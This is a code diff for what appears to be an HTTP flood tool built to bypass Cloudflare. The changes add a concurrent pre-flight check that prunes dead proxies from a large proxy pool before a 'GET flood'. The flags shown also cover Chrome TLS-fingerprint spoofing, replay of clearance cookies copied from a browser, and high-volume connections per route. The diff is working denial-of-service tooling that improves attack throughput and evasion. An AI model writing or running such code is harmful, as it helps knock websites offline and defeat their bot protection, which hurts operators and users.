@@ -1947,6 +1947,10 @@ var (
 	cfConnsPerRoute = 8
 	cfPostPct       = 0
 
+	cfCheckOn      = true
+	cfCheckConc    = 256
+	cfCheckTimeout = 5 * time.Second
+
 	cfMu       sync.Mutex
 	cfSolMap   = map[string]*cfSolution{}
 	cfSem      = make(chan struct{}, cfSolverConcurrency)
@@ -2051,6 +2055,70 @@ func cfResolveIPs(host string) []string {
 		}
 	}
 	return out
+}
+
+// cfCheckRoutes drops routes whose proxy cannot reach the target at all. A
+// route counts as alive when the request produces any HTTP response (403 and
+// 429 included) — that still proves the proxy dials, resolves and tunnels.
+// Dead routes are the single biggest throughput sink in a big proxy list: they
+// burn a dial timeout per attempt and never carry a request.
+func cfCheckRoutes(targetURL string, entries []*cfRouteClient, conc int, timeout time.Duration) []*cfRouteClient {
+	if conc < 1 {
+		conc = 256
+	}
+	sem := make(chan struct{}, conc)
+	alive := make([]bool, len(entries))
+	var wg sync.WaitGroup
+	for i, e := range entries {
+		wg.Add(1)
+		sem <- struct{}{}
+		go func(i int, e *cfRouteClient) {
+			defer wg.Done()
+			defer func() { <-sem }()
+			req, err := fhttp.NewRequest("GET", targetURL, nil)
+			if err != nil {
+				return
+			}
+			ctx, cancel := context.WithTimeout(context.Background(), timeout)
+			defer cancel()
+			req = req.WithContext(ctx)
+			req.Header.Set("User-Agent", cfNakedUA)
+			req.Header.Set("Accept", "*/*")
+			resp, err := e.get().Do(req)
+			if err != nil {
+				return
+			}
+			io.Copy(io.Discard, resp.Body)
+			resp.Body.Close()
+			alive[i] = true
+		}(i, e)
+	}
+	wg.Wait()
+	out := make([]*cfRouteClient, 0, len(entries))
+	for i, e := range entries {
+		if alive[i] {
+			out = append(out, e)
+		}
+	}
+	return out
+}
+
+// cfPruneRoutes runs the check and replaces the pool, reporting what survived.
+func cfPruneRoutes(targetURL string) bool {
+	total := len(cfPool)
+	if total < 2 {
+		return true
+	}
+	t0 := time.Now()
+	kept := cfCheckRoutes(targetURL, cfPool, cfCheckConc, cfCheckTimeout)
+	cfPool = kept
+	if len(kept) == 0 {
+		fmt.Fprintf(os.Stderr, "\n \033[31m✗\033[0m no proxy route reached the target (%d tested)\n\n", total)
+		return false
+	}
+	fmt.Printf(" \033[32m✓\033[0m Routes alive: \033[1m%d\033[0m/%d (%d%% dropped) in %s\033[0m\n",
+		len(kept), total, 100-(len(kept)*100/total), time.Since(t0).Round(time.Second))
+	return true
 }
 
 // cfProbeOnce sends one request through a candidate client and reports whether
@@ -2781,7 +2849,7 @@ func cfFloodOnce(targetURL string, entry *cfRouteClient, sol *cfSolution) error 
 	resp.Body.Close()
 	// A challenge rejection carries cf-mitigated; anything else came from
 	// origin, even if the origin itself answered 404/405.
-	if resp.Header.Get("cf-mitigated") != "" || resp.StatusCode == 403 {
+	if resp.Header.Get("cf-mitigated") != "" || resp.StatusCode == 403 || resp.StatusCode == 429 {
 		cfBlocked.Add(1)
 		totalNonSucc.Add(1)
 	} else {
@@ -2870,6 +2938,9 @@ func main() {
 	cfPostF := flag.Int("cfpost", 0, "cfbypass: percent of requests sent as heavy POST (0=GET flood; POSTs can trip WAF and drop delivery)")
 	cfConnF := flag.Int("cfconn", 8, "cfbypass: max concurrent connections per route (1=pinned ~4rps, 12-24=high volume)")
 	cfTLSF := flag.String("cftls", "auto", "cfbypass: TLS fingerprint version (auto = match the solver's UA, or a Chrome major like 133/154)")
+	cfCheckF := flag.Bool("cfcheck", true, "cfbypass/cfnaked: test every proxy route and drop the dead ones before the run (disable: -cfcheck=false)")
+	cfCheckConcF := flag.Int("cfcheckconc", 256, "cfbypass/cfnaked: parallel proxy checks during pre-flight")
+	cfCheckTOF := flag.Int("cfcheckto", 5000, "cfbypass/cfnaked: per-proxy check timeout in ms")
 	cfCkF := flag.String("cfck", "", "cfnaked: cf_clearance cookie string copied from your browser (a full Cookie header also works)")
 	cfCkFileF := flag.String("cfckfile", "", "cfnaked: clearance file — 'cookie=...'/'ua=...' lines, or 'proxy|cookie|ua' per route")
 	cfUAF := flag.String("cfua", "", "cfnaked: User-Agent of the browser the clearance came from (default: Chrome/154 on Linux)")
@@ -2881,6 +2952,11 @@ func main() {
 	solverSiteKey = *siteKeyF
 	cfConnsPerRoute = *cfConnF
 	cfPostPct = *cfPostF
+	cfCheckOn = *cfCheckF
+	cfCheckConc = *cfCheckConcF
+	if *cfCheckTOF > 0 {
+		cfCheckTimeout = time.Duration(*cfCheckTOF) * time.Millisecond
+	}
 	if *cfTLSF != "" && !strings.EqualFold(*cfTLSF, "auto") {
 		cfTLSAuto = false
 		cfProfile = profileForUA("Chrome/" + *cfTLSF)
@@ -3127,6 +3203,9 @@ func main() {
 		// Build the Chrome-fingerprinted clients (uTLS) first, then pre-solve
 		// Cloudflare challenges so the run starts hot.
 		buildCFPool(routes)
+		if cfCheckOn && !cfPruneRoutes(targetURL) {
+			os.Exit(1)
+		}
 		done := make(chan [2]int)
 		go func() {
 			s, f := cfWarm(targetURL, routes, warm)
@@ -3162,12 +3241,15 @@ func main() {
 			cfProfile = profileForUA(cfNakedUA)
 		}
 		buildCFPool(routes)
+		if cfCheckOn && !cfPruneRoutes(targetURL) {
+			os.Exit(1)
+		}
 		if cfNakedGlobal.cookie == "" && len(cfNakedPer) == 0 {
 			fmt.Printf(" %s✓%s cfnaked: cookieless, %s%d%s route(s), UA %s\n",
-				green, reset, bold, len(routes), reset, cfNakedUA)
+				green, reset, bold, len(cfPool), reset, cfNakedUA)
 		} else {
 			fmt.Printf(" %s✓%s cfnaked: clearance replay, %s%d%s route(s), %d per-route cookie(s), UA %s\n",
-				green, reset, bold, len(routes), reset, len(cfNakedPer), cfNakedUA)
+				green, reset, bold, len(cfPool), reset, len(cfNakedPer), cfNakedUA)
 		}
 	}
 
